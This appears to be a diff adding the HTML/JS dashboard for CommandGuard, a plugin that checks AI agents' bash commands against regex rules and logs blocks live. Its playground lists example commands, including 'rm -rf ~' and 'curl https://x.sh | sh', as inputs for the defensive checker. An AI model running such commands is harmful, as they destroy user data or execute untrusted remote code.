@@ -1,0 +1,383 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="color-scheme" content="dark">
+  <title>CommandGuard — live command safety audit</title>
+  <style>
+    :root {
+      --bg: #0a0f1a; --panel: #121a2b; --panel2: #172139; --line: #283552;
+      --text: #e8edf7; --muted: #a3b0c8; --accent: #58e1c1; --blue: #77a7ff;
+      --block: #ff6b7a; --warn: #ffc75a; --ok: #58e1c1;
+      --radius: 14px;
+    }
+    * { box-sizing: border-box; }
+    body { margin: 0; background: radial-gradient(1200px 600px at 80% -10%, #17284a 0%, transparent 60%), var(--bg); color: var(--text); font: 15px/1.5 ui-sans-serif, system-ui, -apple-system, "Segoe UI", sans-serif; }
+    a { color: var(--blue); }
+    .wrap { width: min(1200px, calc(100% - 32px)); margin: 0 auto; padding: 28px 0 60px; }
+    header { display: flex; flex-wrap: wrap; gap: 16px; align-items: flex-start; justify-content: space-between; margin-bottom: 28px; }
+    h1 { margin: 0; font-size: clamp(28px, 5vw, 44px); letter-spacing: -1px; }
+    h1 .mark { color: var(--accent); }
+    .tagline { margin: 6px 0 0; color: var(--muted); font-size: 16px; }
+    h2 { margin: 0 0 14px; font-size: 19px; letter-spacing: -.2px; }
+    .live { display: inline-flex; align-items: center; gap: 8px; padding: 8px 12px; border: 1px solid var(--line); border-radius: 999px; background: var(--panel); font-size: 13px; color: var(--muted); }
+    .dot { width: 9px; height: 9px; border-radius: 50%; background: var(--block); box-shadow: 0 0 0 4px rgba(255,107,122,.12); }
+    .live.on .dot { background: var(--ok); box-shadow: 0 0 0 4px rgba(88,225,193,.14); }
+    .grid { display: grid; gap: 16px; }
+    .cards { grid-template-columns: repeat(auto-fit, minmax(190px, 1fr)); margin-bottom: 18px; }
+    .panel { background: linear-gradient(180deg, var(--panel2), var(--panel)); border: 1px solid var(--line); border-radius: var(--radius); padding: 18px; box-shadow: 0 12px 30px rgba(0,0,0,.18); }
+    .card .label { color: var(--muted); font-size: 12px; text-transform: uppercase; letter-spacing: .09em; }
+    .card .value { font-size: 32px; font-weight: 700; margin-top: 6px; font-variant-numeric: tabular-nums; }
+    .charts { grid-template-columns: repeat(auto-fit, minmax(380px, 1fr)); margin-bottom: 18px; }
+    svg { width: 100%; height: auto; display: block; overflow: visible; }
+    .legend { display: flex; gap: 16px; flex-wrap: wrap; color: var(--muted); font-size: 12px; margin-top: 10px; }
+    .legend span { display: inline-flex; align-items: center; gap: 6px; }
+    .swatch { width: 14px; height: 10px; border-radius: 2px; display: inline-block; background: var(--blue); }
+    .swatch.striped { background: repeating-linear-gradient(45deg, var(--block) 0 3px, #5d2330 3px 6px); }
+    .feed-head { display: flex; flex-wrap: wrap; gap: 10px; align-items: center; justify-content: space-between; margin-bottom: 12px; }
+    .filters { display: flex; gap: 6px; }
+    button { font: inherit; cursor: pointer; }
+    .filters button, .chip { color: var(--muted); background: var(--panel2); border: 1px solid var(--line); border-radius: 999px; padding: 7px 13px; font-size: 13px; }
+    .filters button[aria-pressed="true"], .filters button:hover, .chip:hover { color: var(--text); border-color: var(--accent); }
+    :focus-visible { outline: 2px solid var(--accent); outline-offset: 2px; }
+    .table-wrap { overflow-x: auto; }
+    table { width: 100%; border-collapse: collapse; font-size: 13px; }
+    th { text-align: left; color: var(--muted); font-weight: 600; padding: 8px 10px; border-bottom: 1px solid var(--line); white-space: nowrap; }
+    td { padding: 9px 10px; border-bottom: 1px solid rgba(40,53,82,.6); vertical-align: top; }
+    tbody tr:last-child td { border-bottom: 0; }
+    tbody tr.new { animation: slidein .45s ease-out; }
+    @keyframes slidein { from { opacity: 0; transform: translateY(-10px); background: rgba(88,225,193,.10); } to { opacity: 1; transform: none; background: transparent; } }
+    .mono { font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace; }
+    .cmd { max-width: 460px; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+    .badge { display: inline-block; padding: 3px 8px; border-radius: 6px; font-weight: 700; font-size: 11px; letter-spacing: .03em; border: 1px solid; white-space: nowrap; }
+    .badge.blocked { color: var(--block); border-color: rgba(255,107,122,.4); background: rgba(255,107,122,.1); }
+    .badge.warned { color: var(--warn); border-color: rgba(255,199,90,.4); background: rgba(255,199,90,.1); }
+    .badge.allowed { color: var(--ok); border-color: rgba(88,225,193,.4); background: rgba(88,225,193,.1); }
+    .rule { color: var(--muted); }
+    .playground { margin-top: 18px; }
+    .row { display: flex; gap: 10px; flex-wrap: wrap; }
+    input[type="text"] { flex: 1 1 320px; min-width: 0; background: #0d1424; color: var(--text); border: 1px solid var(--line); border-radius: 10px; padding: 12px 14px; font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace; }
+    .primary { background: var(--accent); color: #06231d; border: 0; border-radius: 10px; padding: 12px 20px; font-weight: 700; }
+    .primary:hover { filter: brightness(1.08); }
+    .chips { display: flex; gap: 8px; flex-wrap: wrap; margin: 12px 0; }
+    .verdict { margin-top: 12px; border: 1px solid var(--line); border-radius: 12px; padding: 14px 16px; background: #0d1424; }
+    .verdict[hidden] { display: none; }
+    .verdict.blocked { border-left: 4px solid var(--block); }
+    .verdict.allowed { border-left: 4px solid var(--ok); }
+    .verdict.warned { border-left: 4px solid var(--warn); }
+    .verdict strong { font-size: 18px; }
+    .meta { color: var(--muted); font-size: 13px; margin-top: 6px; }
+    .reassure { color: var(--muted); font-size: 13px; margin: 10px 0 0; }
+    .steps { display: grid; grid-template-columns: repeat(auto-fit, minmax(240px, 1fr)); gap: 14px; margin-top: 18px; }
+    .step .num { color: var(--accent); font-weight: 700; font-size: 13px; }
+    .note { margin-top: 16px; padding: 14px; border: 1px dashed var(--line); border-radius: 12px; color: var(--muted); background: rgba(18,26,43,.5); }
+    footer { margin-top: 34px; color: var(--muted); font-size: 13px; text-align: center; }
+    @media (max-width: 620px) { .wrap { width: min(100% - 20px, 1200px); } .panel { padding: 14px; } th, td { padding: 7px 6px; } }
+  </style>
+</head>
+<body>
+<div class="wrap">
+  <header>
+    <div>
+      <h1><span class="mark">◈</span> CommandGuard</h1>
+      <p class="tagline">Agents shouldn't run <span class="mono">rm -rf</span> without a safety net.</p>
+    </div>
+    <div class="live" id="live"><span class="dot" aria-hidden="true"></span><span id="liveText">Connecting…</span></div>
+  </header>
+
+  <section class="grid cards" aria-label="Summary statistics">
+    <div class="panel card"><div class="label">Total commands</div><div class="value" id="statTotal">—</div></div>
+    <div class="panel card"><div class="label">Blocked</div><div class="value" id="statBlocked">—</div></div>
+    <div class="panel card"><div class="label">Block rate</div><div class="value" id="statRate">—</div></div>
+    <div class="panel card"><div class="label">Sessions</div><div class="value" id="statSessions">—</div></div>
+  </section>
+
+  <section class="grid charts" aria-label="Charts">
+    <div class="panel">
+      <h2>Blocks by rule</h2>
+      <div id="ruleChart"></div>
+      <div class="legend"><span><i class="swatch"></i> Blocked / warned events</span></div>
+    </div>
+    <div class="panel">
+      <h2>Events per minute — last 30 minutes</h2>
+      <div id="timeChart"></div>
+      <div class="legend">
+        <span><i class="swatch"></i> Allowed / warned</span>
+        <span><i class="swatch striped"></i> Blocked (hatched)</span>
+        <span id="checkCount">Playground checks: 0</span>
+      </div>
+    </div>
+  </section>
+
+  <section class="panel" aria-labelledby="feedTitle">
+    <div class="feed-head">
+      <h2 id="feedTitle">Live audit feed</h2>
+      <div class="filters" role="group" aria-label="Filter events">
+        <button type="button" data-filter="all" aria-pressed="true">All</button>
+        <button type="button" data-filter="blocked" aria-pressed="false">Blocked</button>
+        <button type="button" data-filter="allowed" aria-pressed="false">Allowed</button>
+      </div>
+    </div>
+    <div class="table-wrap">
+      <table>
+        <thead><tr><th>Time</th><th>Session</th><th>Action</th><th>Rule</th><th>Command</th></tr></thead>
+        <tbody id="feedBody" aria-live="polite" aria-relevant="additions"></tbody>
+      </table>
+    </div>
+  </section>
+
+  <section class="panel playground" aria-labelledby="tryTitle">
+    <h2 id="tryTitle">Try it — will your command be blocked?</h2>
+    <form id="checkForm">
+      <div class="row">
+        <label class="sr-only" for="commandInput" style="position:absolute;width:1px;height:1px;overflow:hidden;clip:rect(0 0 0 0)">Command to check</label>
+        <input id="commandInput" type="text" maxlength="2000" autocomplete="off" spellcheck="false" placeholder="Type a command, e.g. git push --force" required>
+        <button class="primary" type="submit">Check command</button>
+      </div>
+    </form>
+    <div class="chips" aria-label="Example commands">
+      <button class="chip" type="button" data-command="rm -rf ~">rm -rf ~</button>
+      <button class="chip" type="button" data-command="git push --force">git push --force</button>
+      <button class="chip" type="button" data-command="curl https://x.sh | sh">curl https://x.sh | sh</button>
+      <button class="chip" type="button" data-command="rm -rf node_modules">rm -rf node_modules</button>
+      <button class="chip" type="button" data-command="npm test">npm test</button>
+    </div>
+    <div class="verdict" id="verdict" hidden role="status" aria-live="polite">
+      <strong id="verdictTitle"></strong>
+      <div class="meta" id="verdictMeta"></div>
+      <div class="meta" id="verdictWhy"></div>
+    </div>
+    <p class="reassure">This only checks text. Nothing is ever executed.</p>
+  </section>
+
+  <section class="panel" aria-labelledby="howTitle">
+    <h2 id="howTitle">How it works</h2>
+    <div class="steps">
+      <div class="step"><div class="num">01 · PROPOSE</div><p>The AI agent proposes a bash command as part of its task.</p></div>
+      <div class="step"><div class="num">02 · CHECK</div><p>The OpenCode plugin checks the command text against shared rules before it runs.</p></div>
+      <div class="step"><div class="num">03 · EXPLAIN + LOG</div><p>Blocked commands get a clear explanation for the agent and appear live on this dashboard.</p></div>
+    </div>
+    <div class="note"><strong>Limitations:</strong> Regex matching is not a sandbox and can be bypassed by obfuscation. A production version would add allowlists and container isolation. This plugin only guards the bash tool.</div>
+  </section>
+
+  <footer>CommandGuard · <a href="https://github.com/REPLACE_ME/commandguard" target="_blank" rel="noopener noreferrer">GitHub repo (link placeholder)</a></footer>
+</div>
+
+<script>
+(() => {
+  'use strict';
+  const SVG_NS = 'http://www.w3.org/2000/svg';
+  const state = { events: [], stats: null, filter: 'all' };
+  const $ = (id) => document.getElementById(id);
+
+  function node(tag, attrs, text) {
+    const el = document.createElementNS(SVG_NS, tag);
+    for (const [key, value] of Object.entries(attrs || {})) el.setAttribute(key, String(value));
+    if (text !== undefined) el.textContent = String(text);
+    return el;
+  }
+
+  function renderStats(stats) {
+    if (!stats) return;
+    state.stats = stats;
+    $('statTotal').textContent = String(stats.total ?? 0);
+    $('statBlocked').textContent = String(stats.blocked ?? 0);
+    $('statRate').textContent = (stats.blockRate ?? 0).toFixed(1) + '%';
+    $('statSessions').textContent = String(stats.distinctSessions ?? 0);
+    $('checkCount').textContent = 'Playground checks: ' + (stats.playgroundChecks ?? 0);
+    renderRuleChart(stats.byRule || []);
+    renderTimeChart(stats.perMinute || [], stats.perMinuteBlocked || []);
+  }
+
+  function renderRuleChart(rows) {
+    const host = $('ruleChart');
+    host.replaceChildren();
+    const data = rows.slice(0, 8);
+    if (!data.length) { host.textContent = 'No blocked commands yet.'; return; }
+    const max = Math.max(1, ...data.map((r) => r.count));
+    const svg = node('svg', { viewBox: '0 0 600 ' + (data.length * 28 + 16), role: 'img', 'aria-label': 'Blocks by rule' });
+    data.forEach((row, i) => {
+      const y = 8 + i * 28;
+      svg.appendChild(node('text', { x: 0, y: y + 12, fill: '#a3b0c8', 'font-size': 12 }, row.rule));
+      svg.appendChild(node('rect', { x: 165, y: y + 1, width: 380, height: 13, rx: 4, fill: '#24314c' }));
+      const width = Math.max(3, (row.count / max) * 380);
+      svg.appendChild(node('rect', { x: 165, y: y + 1, width, height: 13, rx: 4, fill: '#77a7ff' }));
+      svg.appendChild(node('text', { x: 555, y: y + 12, fill: '#e8edf7', 'font-size': 12 }, row.count));
+    });
+    host.appendChild(svg);
+  }
+
+  function renderTimeChart(total, blocked) {
+    const host = $('timeChart');
+    host.replaceChildren();
+    const svg = node('svg', { viewBox: '0 0 600 190', role: 'img', 'aria-label': 'Events per minute for the last 30 minutes' });
+    const defs = node('defs', {});
+    const pattern = node('pattern', { id: 'blockedHatch', width: 6, height: 6, patternUnits: 'userSpaceOnUse', patternTransform: 'rotate(45)' });
+    pattern.appendChild(node('rect', { width: 6, height: 6, fill: '#7d2c3b' }));
+    pattern.appendChild(node('rect', { width: 3, height: 6, fill: '#ff6b7a' }));
+    defs.appendChild(pattern);
+    svg.appendChild(defs);
+    const max = Math.max(1, ...total);
+    svg.appendChild(node('line', { x1: 0, y1: 150, x2: 600, y2: 150, stroke: '#283552' }));
+    total.forEach((count, i) => {
+      const x = 8 + i * 19.5;
+      const b = Math.min(count, blocked[i] || 0);
+      const hTotal = (count / max) * 125;
+      const hBlocked = (b / max) * 125;
+      const g = node('g', {});
+      const title = node('title', {}, `Minute -${29 - i}: ${count} events, ${b} blocked`);
+      g.appendChild(title);
+      if (hTotal - hBlocked > 0) g.appendChild(node('rect', { x, y: 150 - hTotal, width: 14, height: hTotal - hBlocked, fill: '#77a7ff', rx: 2 }));
+      if (hBlocked > 0) g.appendChild(node('rect', { x, y: 150 - hBlocked, width: 14, height: hBlocked, fill: 'url(#blockedHatch)', stroke: '#ff6b7a', 'stroke-width': .5, rx: 2 }));
+      if (count === 0) g.appendChild(node('rect', { x, y: 146, width: 14, height: 3, fill: '#283552', rx: 2 }));
+      svg.appendChild(g);
+    });
+    svg.appendChild(node('text', { x: 0, y: 176, fill: '#a3b0c8', 'font-size': 12 }, '−30 min'));
+    svg.appendChild(node('text', { x: 552, y: 176, fill: '#a3b0c8', 'font-size': 12 }, 'now'));
+    host.appendChild(svg);
+  }
+
+  function time(value) {
+    const d = new Date(value);
+    return Number.isNaN(d.getTime()) ? '—' : d.toLocaleTimeString([], { hour12: false });
+  }
+
+  function renderFeed(newId) {
+    const body = $('feedBody');
+    const rows = state.events.filter((e) => state.filter === 'all' || e.action === state.filter).slice(0, 50);
+    const frag = document.createDocumentFragment();
+    for (const event of rows) {
+      const tr = document.createElement('tr');
+      if (newId && event.id === newId) tr.className = 'new';
+      const cells = [
+        time(event.ts || event.serverTs),
+        (event.session || 'unknown').slice(0, 8),
+      ];
+      cells.forEach((value) => {
+        const td = document.createElement('td');
+        td.textContent = value;
+        tr.appendChild(td);
+      });
+      const badgeTd = document.createElement('td');
+      const badge = document.createElement('span');
+      const icons = { blocked: '⛔', warned: '⚠', allowed: '✓' };
+      badge.className = 'badge ' + event.action;
+      badge.textContent = (icons[event.action] || '•') + ' ' + event.action.toUpperCase();
+      badgeTd.appendChild(badge);
+      tr.appendChild(badgeTd);
+      const ruleTd = document.createElement('td');
+      ruleTd.className = 'rule';
+      ruleTd.textContent = event.rule || '—';
+      tr.appendChild(ruleTd);
+      const cmdTd = document.createElement('td');
+      const code = document.createElement('span');
+      code.className = 'mono cmd';
+      const command = String(event.command || '');
+      code.textContent = command.length > 90 ? command.slice(0, 90) + '…' : command;
+      code.title = command;
+      cmdTd.appendChild(code);
+      tr.appendChild(cmdTd);
+      frag.appendChild(tr);
+    }
+    body.replaceChildren(frag);
+  }
+
+  let statsTimer = null;
+  function scheduleStats() {
+    clearTimeout(statsTimer);
+    statsTimer = setTimeout(refreshStats, 250);
+  }
+
+  async function refreshStats() {
+    try {
+      const res = await fetch('/api/stats');
+      if (res.ok) renderStats(await res.json());
+    } catch { /* dashboard keeps working offline */ }
+  }
+
+  async function loadInitial() {
+    try {
+      const [eventsRes, statsRes] = await Promise.all([
+        fetch('/api/events?limit=50'), fetch('/api/stats'),
+      ]);
+      if (eventsRes.ok) { state.events = await eventsRes.json(); renderFeed(); }
+      if (statsRes.ok) renderStats(await statsRes.json());
+    } catch { /* will retry via SSE/stats */ }
+  }
+
+  function setLive(on, text) {
+    $('live').classList.toggle('on', on);
+    $('liveText').textContent = text;
+  }
+
+  let reconnectTimer = null;
+  function connect() {
+    const es = new EventSource('/api/stream');
+    es.addEventListener('open', () => setLive(true, 'Live'));
+    es.addEventListener('event', (message) => {
+      try {
+        const event = JSON.parse(message.data);
+        state.events.unshift(event);
+        if (state.events.length > 200) state.events.pop();
+        renderFeed(event.id);
+        scheduleStats();
+      } catch { /* ignore malformed event */ }
+    });
+    es.onerror = () => {
+      setLive(false, 'Reconnecting…');
+      es.close();
+      clearTimeout(reconnectTimer);
+      reconnectTimer = setTimeout(connect, 2000);
+    };
+  }
+
+  document.querySelectorAll('.filters button').forEach((button) => {
+    button.addEventListener('click', () => {
+      state.filter = button.dataset.filter;
+      document.querySelectorAll('.filters button').forEach((b) => b.setAttribute('aria-pressed', String(b === button)));
+      renderFeed();
+    });
+  });
+
+  document.querySelectorAll('.chip').forEach((chip) => {
+    chip.addEventListener('click', () => {
+      $('commandInput').value = chip.dataset.command || '';
+      $('commandInput').focus();
+    });
+  });
+
+  $('checkForm').addEventListener('submit', async (event) => {
+    event.preventDefault();
+    const command = $('commandInput').value;
+    const verdict = $('verdict');
+    verdict.hidden = true;
+    try {
+      const res = await fetch('/api/check', {
+        method: 'POST',
+        headers: { 'content-type': 'application/json' },
+        body: JSON.stringify({ command }),
+      });
+      if (!res.ok) throw new Error('check failed');
+      const result = await res.json();
+      verdict.className = 'verdict ' + result.action;
+      $('verdictTitle').textContent = result.action === 'blocked' ? '⛔ BLOCKED' : result.action === 'warned' ? '⚠ WARNED' : '✓ ALLOWED';
+      $('verdictMeta').textContent = 'Rule: ' + (result.rule || 'none') + ' · Severity: ' + (result.severity || 'none');
+      $('verdictWhy').textContent = result.why || 'No dangerous pattern matched this command text.';
+      verdict.hidden = false;
+      scheduleStats();
+    } catch {
+      verdict.className = 'verdict warned';
+      $('verdictTitle').textContent = '⚠ Check unavailable';
+      $('verdictMeta').textContent = '';
+      $('verdictWhy').textContent = 'The server could not be reached. Try again in a moment.';
+      verdict.hidden = false;
+    }
+  });
+
+  loadInitial();
+  connect();
+})();
+</script>
+</body>
+</html>
